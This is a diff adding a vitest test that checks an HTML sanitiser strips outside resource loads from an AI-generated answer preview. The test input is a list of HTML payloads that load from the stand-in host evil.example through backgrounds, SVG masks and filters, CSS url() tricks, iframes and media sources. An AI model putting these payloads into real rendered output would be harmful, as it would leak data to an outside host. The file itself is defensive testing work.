@@ -1,7 +1,7 @@
 import { describe, it, expect, afterEach } from "vitest";
 import { Editor } from "@tiptap/core";
 import { editorExtensions } from "../src/cards/markdown";
-import { aroundCursor, previewHtml, selectionMarkdown } from "../src/reader/ai/ai-text";
+import { aroundCursor, mediaIn, previewHtml, selectionMarkdown } from "../src/reader/ai/ai-text";
 import { renderMarkdown } from "../src/cards/markdown";
 
 // every editor made here is destroyed after its test (even a failing one): a live one's DOM observer would run after
@@ -56,4 +56,20 @@ describe("AI 生成's answer loads nothing from elsewhere", () => {
     expect(html).toContain('src="/api/files/f2/display"');
   });
 
+  it("takes out every other way of loading: backgrounds, SVG masks and filters, styles; a link stays", () => {
+    const evil = "https://evil.example/?d=1";
+    for (const html of [
+      `<table background="${evil}"><tbody><tr><td background="${evil}">x</td></tr></tbody></table>`,
+      `<svg><rect mask="url(${evil})" filter="url(${evil}#a)" cursor="url(${evil}),auto"></rect></svg>`,
+      `<svg><filter><feImage href="${evil}"></feImage></filter><image href="${evil}"></image><use href="${evil}#a"></use></svg>`,
+      `<p style="background:url(${evil})">x</p>`, `<p style="background:\\75rl(${evil})">x</p>`, `<style>p{background:url(${evil})}</style>`,
+      `<input type="image" src="${evil}">`, `<iframe src="${evil}"></iframe>`, `<link rel="stylesheet" href="${evil}">`,
+      `<video><source src="${evil}"></video>`, `<picture><source srcset="${evil}"><img src="/api/files/a/display"></picture>`,
+    ]) expect(previewHtml(html), html).not.toContain("evil.example");
+    expect(previewHtml('<a href="https://a.example/" title="url(x)">去</a><p style="color: red">紅</p>')).toBe('<a href="https://a.example/" title="url(x)">去</a><p style="color: red">紅</p>');
+    // what the owner's text shows already may go on being shown; another is seen as it is written
+    const known = mediaIn('<img src="https://old.example/a.png">');
+    expect(previewHtml(`<img src="https://old.example/a.png"><img src="${evil}" alt="圖">`, known, (alt, src) => `![${alt}](${src})`))
+      .toBe(`<img src="https://old.example/a.png">![圖](${evil})`);
+  });
 });
